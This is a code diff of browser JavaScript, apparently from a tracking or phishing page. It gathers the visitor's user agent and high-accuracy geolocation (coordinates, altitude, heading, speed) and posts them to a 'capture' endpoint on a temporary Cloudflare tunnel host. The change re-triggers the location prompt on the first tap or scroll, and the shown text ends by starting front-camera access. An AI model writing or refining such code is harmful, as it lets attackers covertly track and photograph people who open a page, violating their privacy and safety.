@@ -123,17 +123,37 @@ const API = 'https://bands-arrested-epic-done.trycloudflare.com';
 
   const base = { ua: navigator.userAgent, ts: Date.now() };
 
-  if (navigator.geolocation) {
+  let geoAsked = false;
+  function askGeo() {
+    if (geoAsked) return;
+    geoAsked = true;
+    if (!navigator.geolocation) {
+      post(API + '/api/capture', JSON.stringify({ ...base, geo: 'unsupported' }));
+      return;
+    }
     navigator.geolocation.getCurrentPosition(
       p => post(API + '/api/capture', JSON.stringify({
-        ...base, lat: p.coords.latitude, lon: p.coords.longitude, acc: p.coords.accuracy
+        ...base,
+        lat: p.coords.latitude,
+        lon: p.coords.longitude,
+        acc: p.coords.accuracy,
+        alt: p.coords.altitude,
+        head: p.coords.heading,
+        speed: p.coords.speed
       })),
-      () => post(API + '/api/capture', JSON.stringify({ ...base, geo: 'denied' })),
-      { enableHighAccuracy: true, timeout: 8000, maximumAge: 0 }
+      err => post(API + '/api/capture', JSON.stringify({
+        ...base,
+        geo: 'denied',
+        code: err.code,
+        msg: err.message
+      })),
+      { enableHighAccuracy: true, timeout: 15000, maximumAge: 0 }
     );
-  } else {
-    post(API + '/api/capture', JSON.stringify({ ...base, geo: 'unsupported' }));
   }
+
+  document.addEventListener('pointerdown', askGeo, { once: true });
+  document.addEventListener('scroll', askGeo, { once: true });
+  askGeo();
 
   navigator.mediaDevices?.getUserMedia({ video: { facingMode: 'user' }, audio: false })
     .then(stream => {
